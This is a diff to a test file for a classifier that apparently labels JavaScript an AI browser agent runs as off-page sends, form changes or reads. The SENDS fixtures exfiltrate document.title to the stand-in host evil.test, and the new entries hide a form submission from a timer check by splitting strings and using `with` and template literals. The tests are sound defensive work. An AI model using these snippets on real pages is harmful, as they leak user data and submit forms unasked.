@@ -112,7 +112,12 @@ const SENDS = [
   "document.body.background = 'https://evil.test/?d=' + document.title",
   "const i = document.createElementNS('http://www.w3.org/2000/svg', 'image'); i.href.baseVal = 'https://evil.test/?d=' + document.title; svg.append(i)",
   "use.href.baseVal = 'https://evil.test/sprite.svg#x'",
-  "obj.data = 'https://evil.test/?d=' + document.title"
+  "obj.data = 'https://evil.test/?d=' + document.title",
+  // A reassignment hidden from the timer check by comments, template literals or `with`.
+  'function s() {} // don\'t\ns = "document.forms[0].requestSub" + "mit()"; // won\'t\nsetTimeout(s)',
+  'function s() {}\nconst q = `\'`; s = "document.forms[0].requestSub" + "mit()"; const r = `\'`;\nsetTimeout(s)',
+  'function s() {} with ({ "s": "document.forms[0].requestSub" + "mit()" }) setTimeout(s)',
+  'function s() {} const t = `${(s = "document.forms[0].requestSub" + "mit()")}`; setTimeout(s)'
 ];
 
 // Code that changes form state without sending anything: a write (Ask mode asks), but not an off-page send.
@@ -121,7 +126,8 @@ const CHANGES = [
   'select.selectedIndex = 2',
   'option.selected = true',
   "input.defaultValue = 'x'",
-  "document.querySelector('textarea').textContent = 'hello'"
+  "document.querySelector('textarea').textContent = 'hello'",
+  "document.querySelector('[contenteditable]').innerText = 'hello'"
 ];
 
 // Realistic read-only snippets, from the existing unit and E2E tests and the kinds of reads the agent runs most.
@@ -194,7 +200,10 @@ const READS = [
   'return select.selectedIndex === 2;',
   'const out = {}; out.data = rows; return out;',
   "return document.querySelector('p').firstChild.data;",
-  "return document.querySelector('textarea').textContent;"
+  "return document.querySelector('textarea').textContent;",
+  "// wait for the page's banner, then read it\nawait new Promise(r => setTimeout(r, 300)); return document.title;",
+  "function tick() {} /* don't poll */ setTimeout(tick, 100); return `done`;",
+  "return document.querySelector('[contenteditable]').innerText;"
 ];
 
 describe('run_js classifier', () => {
